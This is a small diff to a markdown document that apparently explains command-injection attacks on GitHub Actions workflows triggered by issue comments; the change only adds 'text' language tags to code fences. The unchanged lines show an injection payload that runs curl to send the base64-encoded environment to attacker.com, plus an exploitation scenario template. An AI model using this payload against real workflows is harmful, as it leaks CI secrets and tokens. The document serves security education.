@@ -65,7 +65,8 @@ jobs:
 ```
 
 **Payload comment:**
-```
+
+```text
 /greet"; curl https://attacker.com/$(env | base64) #
 ```
 
@@ -175,7 +176,7 @@ jobs:
 
 ## Exploitation Scenario Template
 
-```
+```text
 ATTACK: Unauthorized Command via issue_comment
 ENTRY: Attacker comments on a public issue/PR
 PAYLOAD: Comment body containing "/[command]" [+ optional injection]
